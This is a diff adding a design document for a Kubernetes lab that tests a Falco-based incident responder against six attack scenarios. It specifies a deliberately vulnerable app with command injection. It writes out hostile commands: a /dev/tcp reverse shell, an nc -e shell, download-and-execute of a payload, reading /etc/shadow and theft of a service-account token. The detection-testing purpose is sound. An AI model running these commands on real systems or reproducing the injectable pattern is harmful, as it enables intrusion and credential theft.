@@ -1,0 +1,163 @@
+# Attack Scenarios
+
+Version 0.1 (draft). Implements FR-LAB-01..04 and supports G1/G2.
+
+> All attack activity runs inside the lab cluster against lab targets. Listeners, payload servers and the fake mining pool run in namespace `attacker`. No script references a public IP, the host, or any system outside the cluster.
+
+## 1. Lab target: vulnerable-app
+
+**INTENTIONALLY VULNERABLE, LAB ONLY.** The banner appears in the app's root response, its README, the image label `org.opencontainers.image.description`, and the Deployment annotation.
+
+| Property | Value | Why |
+|---|---|---|
+| Framework | Small FastAPI (or Flask) app | Same language as the responder; a realistic Python web service. |
+| Entry point | `GET /api/diagnostics?host=<value>` runs `ping -c 1 <value>` through `subprocess.run(..., shell=True)` | Classic command injection (CWE-78). `;`, `&&`, `$( )` all work. |
+| Exposure | `ClusterIP` Service only; local access through `kubectl port-forward` | Never reachable from outside the VM. |
+| Runs as | root (UID 0) | Needed so scenario 2 can actually read `/etc/shadow`. Falco's open-read rules fire on successful opens. |
+| Root filesystem | writable; **no** `emptyDir` on `/tmp` | "Drop and execute new binary" relies on the file being in the container's overlay upper layer. An `emptyDir` on `/tmp` would hide scenario 4 from that rule. |
+| ServiceAccount token | `automountServiceAccountToken: true`, SA with a read-only Role in `vuln-app` | Gives scenario 5 something to find. Documented as a deliberate weakness. |
+| Tools in image | `bash`, `curl`, `iputils-ping`; `DECISION`: `netcat-traditional` | `bash` for `/dev/tcp` reverse shell; `nc -e` only exists in the traditional netcat build and is needed if the Netcat RCE rule should fire too. |
+| Labels | `app.kubernetes.io/name: vulnerable-app` | Used by Service, ReplicaSet and an example allow-NetworkPolicy (see TC-ISO-03). |
+
+Deliberate weaknesses are listed in the app's README: command injection, root user, writable root filesystem, mounted SA token, extra tools in the image.
+
+## 2. Rule priorities
+
+Priority values are **not written here on purpose**. The brief requires them to come from the installed rules file. After installing Falco, record them with:
+
+```bash
+kubectl -n falco exec ds/falco -c falco -- \
+  grep -A 30 -E '^- rule: (Terminal shell in container|Read sensitive file untrusted|Redirect STDOUT/STDIN to Network Connection in Container|Netcat Remote Code Execution in Container|Drop and execute new binary in container|Contact K8S API Server From Container|Search Private Keys or Passwords)$' \
+  /etc/falco/falco_rules.yaml | grep -E '^- rule:|^  priority:'
+```
+
+(`VERIFY` the container name and rules file path in the 0.45.x chart.) Copy the output into the table below and into the README MITRE table.
+
+| Rule | Priority (installed) | Falco version |
+|---|---|---|
+| Terminal shell in container | `[REAL DATA]` | `[REAL DATA]` |
+| Read sensitive file untrusted | `[REAL DATA]` | |
+| Redirect STDOUT/STDIN to Network Connection in Container | `[REAL DATA]` | |
+| Netcat Remote Code Execution in Container | `[REAL DATA]` | |
+| Drop and execute new binary in container | `[REAL DATA]` | |
+| Contact K8S API Server From Container | `[REAL DATA]` | |
+| Search Private Keys or Passwords | `[REAL DATA]` | |
+| Kestrel Outbound Connection to Mining Pool Port | CRITICAL (we define it) | n/a |
+
+## 3. Kubernetes context in Falco output
+
+The responder needs `k8s.ns.name`, `k8s.pod.name` and `container.id` in `output_fields`. The brief notes these appear "according to the rule's output". Not every stable rule's output necessarily includes the k8s fields. Two checks before relying on it:
+
+1. Inspect each rule's `output:` line in the installed file.
+2. If any rule lacks the fields, configure Falco to append them to every syscall rule's output (the `append_output` setting in `falco.yaml`, exposed through the chart; `VERIFY` exact key in the 0.45.x chart and config reference).
+
+Without this, the responder ignores the event with `missing_pod_context`, which is safe but defeats the scenario. This is risk R-03 in [risks-and-open-questions.md](risks-and-open-questions.md).
+
+## 4. Scenario index
+
+| # | Scenario | MITRE ATT&CK | Detection rule | Policy rule | Actions | Command |
+|---|---|---|---|---|---|---|
+| 1 | Interactive shell in container | T1609 | Terminal shell in container | `shell-in-container` | label, notify | `make attack-1` |
+| 2 | Read `/etc/shadow` via command injection | T1003.008 | Read sensitive file untrusted | `sensitive-file-read` | label, isolate, collect_evidence, notify | `make attack-2` |
+| 3 | Reverse shell to listener in `attacker` | T1059 | Redirect STDOUT/STDIN to Network Connection in Container; Netcat RCE (optional) | `reverse-shell` | label, isolate, collect_evidence, terminate, notify | `make attack-3` |
+| 4 | Download binary to `/tmp` and run it | T1105 | Drop and execute new binary in container | `container-drift` | label, isolate, collect_evidence, terminate, notify | `make attack-4` |
+| 5 | Kubernetes API recon with SA token | T1613, T1552.007 | Contact K8S API Server From Container | `k8s-api-recon` | label, isolate, collect_evidence, notify | `make attack-5` |
+| 6 | Connection to local "mining pool" | T1496 | Kestrel Outbound Connection to Mining Pool Port (custom) | `crypto-mining` | label, isolate, collect_evidence, terminate, notify | `make attack-6` |
+| all | Run 1..6 in sequence, waiting for each response | | | | | `make attack-all` |
+
+Each script:
+
+- prints and logs `attack_start_ns` (from `date +%s%N`) before the first malicious step, used for detection latency;
+- waits for the expected Kestrel Event on the pod (or times out after 60 s);
+- prints a PASS/FAIL line per expected action;
+- recreates the vulnerable-app Deployment pod if the previous scenario terminated it (`kubectl rollout status`).
+
+Common helper: `inject '<cmd>'` sends `curl -s "http://vulnerable-app.vuln-app.svc/api/diagnostics?host=127.0.0.1;<urlencoded cmd>"` from the attacker runner pod with `kubectl -n attacker exec deploy/attacker -- ...`.
+
+## 5. Scenarios in detail
+
+### Scenario 1: Interactive shell (T1609)
+
+- **Story:** someone with cluster access opens a shell in the app container. Could be an admin, could be stolen credentials.
+- **Steps:** `kubectl -n vuln-app exec -it deploy/vulnerable-app -- /bin/bash -c 'id; sleep 5'` run with a pseudo-terminal (the script uses `script -qc` to allocate a TTY non-interactively).
+- **Why it fires:** the rule requires a shell with a TTY. Command injection (no TTY) does not trigger it.
+- **Expected response:** labels `kestrel.io/flagged=true`, annotations set; Discord summary. No quarantine label, no NetworkPolicy change, pod keeps running.
+- **Pass:** pod Ready and unchanged except label/annotations; no `KestrelIsolated` Event.
+- **Note:** this is the only scenario run from outside a pod (kubectl from the operator shell), because the technique itself is the Kubernetes exec API.
+
+### Scenario 2: Read /etc/shadow (T1003.008)
+
+- **Steps:** `inject 'cat /etc/shadow'`.
+- **Expected detection:** Read sensitive file untrusted (the parent is the app's Python process via `sh`; `VERIFY` it is not covered by an exception macro in the installed rules).
+- **Expected response:** flagged, quarantine label, detached labels, quarantine NetworkPolicy present, evidence directory with manifest, Discord summary. Pod still running.
+- **Pass:** `curl` to the Service from the attacker pod now fails (pod has no Service endpoints and no ingress); evidence `sha256sum -c` passes.
+
+### Scenario 3: Reverse shell (T1059)
+
+- **Setup:** attacker pod runs a listener on TCP **9001** (`nc -lvkp 9001` or `socat`). Port 4444 is deliberately avoided because scenario 6 treats 4444 as a mining pool port, and overlap would make one attack trigger two policies.
+- **Steps:** `inject 'bash -c "bash -i >& /dev/tcp/attacker.attacker.svc/9001 0>&1"'`, then the script sends `id` and `hostname` through the listener to prove the session is live.
+- **Expected detection:** Redirect STDOUT/STDIN to Network Connection in Container. With `netcat-traditional` installed, a second variant `nc -e /bin/sh attacker.attacker.svc 9001` covers Netcat RCE.
+- **Expected response:** full chain, ending with pod deleted (UID precondition) and a fresh pod from the ReplicaSet.
+- **Pass:** evidence written before `KestrelTerminated` (compare file mtimes and Event timestamps); listener session ends.
+- **TC-ISO-02 (established connection test):** run this scenario with a policy override that stops after `isolate` (no `terminate`). After `KestrelIsolated`, send a command through the existing session.
+  - **Hypothesis:** the session survives, because kube-router's iptables rules typically accept `ESTABLISHED,RELATED` traffic before policy chains (conntrack). New connections are blocked.
+  - Record the result (survives / dropped, with the iptables evidence from `iptables-save` on the node) in the README limitations. If the session survives, it is the main argument for `terminate` in this policy.
+
+### Scenario 4: Drop and execute (T1105)
+
+- **Setup:** attacker pod serves a benign static binary over HTTP on port 8000 (for example a statically linked program that prints `kestrel-drift-test` and exits). The binary is not present in the vulnerable-app image.
+- **Steps:** `inject 'curl -so /tmp/payload http://attacker.attacker.svc:8000/payload && chmod +x /tmp/payload && /tmp/payload'`.
+- **Expected detection:** Drop and execute new binary in container (executable in the overlay upper layer).
+- **Expected response:** full chain.
+- **Pass:** `/tmp/payload` hash recorded in `collection.json` if the pod still exists when evidence is collected (`DECISION`: copying files out of the container needs `pods/exec`, which RBAC does not grant; v1 records only what the API exposes).
+
+### Scenario 5: Kubernetes API recon (T1613, T1552.007)
+
+- **Steps:** `inject 'TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token); curl -sk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/namespaces/vuln-app/pods'`.
+- **Expected detection:** Contact K8S API Server From Container. The rule identifies the API server by name or IP; `VERIFY` it fires on k3s where the service IP is `10.43.0.1` (risk R-02).
+- **Expected response:** label, isolate, evidence, notify. Pod kept for investigation.
+- **Recommendation shown in Discord and runbook:** set `automountServiceAccountToken: false` on workloads that do not call the API.
+
+### Scenario 6: Mining pool connection (T1496)
+
+- **Setup:** attacker pod listens on 3333 and 4444 as a fake pool (accepts and holds the connection, sends nothing meaningful).
+- **Steps:** `inject 'python3 -c "import socket,time; s=socket.create_connection((\"attacker.attacker.svc\",3333)); time.sleep(30)"'`. Plain connect, no stdin/stdout redirection, so the reverse shell rule does not also fire.
+- **Expected detection:** custom rule below.
+- **Expected response:** label, isolate (cuts egress for new connections), evidence, terminate, notify.
+
+Custom rule draft for `infra/falco/rules/kestrel_rules.yaml`. **Draft, must be validated** with Falco's rule validation (`falco -V <file>` or the chart's equivalent) and by scenario 6 itself:
+
+```yaml
+- list: kestrel_miner_pool_ports
+  items: [3333, 4444]
+
+- rule: Kestrel Outbound Connection to Mining Pool Port
+  desc: >
+    A container opened an outbound connection to a port commonly used by
+    cryptocurrency mining pools. Kestrel custom rule for lab scenario 6.
+  condition: >
+    outbound and container
+    and fd.sport in (kestrel_miner_pool_ports)
+  output: >
+    Outbound connection to mining pool port
+    (connection=%fd.name proc.cmdline=%proc.cmdline user.name=%user.name
+    container.id=%container.id k8s.ns.name=%k8s.ns.name k8s.pod.name=%k8s.pod.name)
+  priority: CRITICAL
+  tags: [kestrel, container, network, mitre_impact, T1496]
+```
+
+Notes to verify: the `outbound` macro exists in the installed stable rules file; `fd.sport` is the server port for an outbound connection (this is how the upstream sandbox miner rule is written); the custom file is loaded after `falco_rules.yaml` so the macro resolves.
+
+## 6. Additional test cases
+
+| ID | Purpose | Steps | Expected |
+|---|---|---|---|
+| TC-ISO-01 | Isolation blocks new connections | After scenario 2, from attacker pod `curl` the pod IP directly; from the pod `curl` the attacker service. | Both fail. |
+| TC-ISO-02 | Established connections | See scenario 3. | Documented result. |
+| TC-ISO-03 | Residual allow policy | Pre-create `allow-all-ingress` (`podSelector: {}`, ingress from anywhere) in `vuln-app`; run scenario 2. | `isolate` result `partial`, Event `KestrelIsolationPartial` naming the policy, Discord says partial. |
+| TC-SAF-01 | Protected namespace | Run a shell rule trigger in a pod in `monitoring` (or post a synthetic event). | Audit `protected_namespace`; no write to that namespace. |
+| TC-SAF-02 | Event flood | Post 200 synthetic events for distinct pods in 10 s. | At most `capacity` + refill incidents act; rest `rate_limited`. |
+| TC-SAF-03 | Dry-run is inert | Dry-run on; run scenario 4. | No `resourceVersion` change in `vuln-app`; no files under `/evidence`. |
+| TC-SAF-04 | Dedup | Repeat scenario 2 command 5 times in 10 s. | One incident, four deduplicated. |
+| TC-SAF-05 | Spoofed webhook | POST without token, with wrong token, with oversize body. | `401`, `401`, `413`; counters increase. |
+| TC-SAF-06 | Stale event | Post a synthetic event naming a pod that exists but a `container.id` not in it. | `container_mismatch`, no action. |
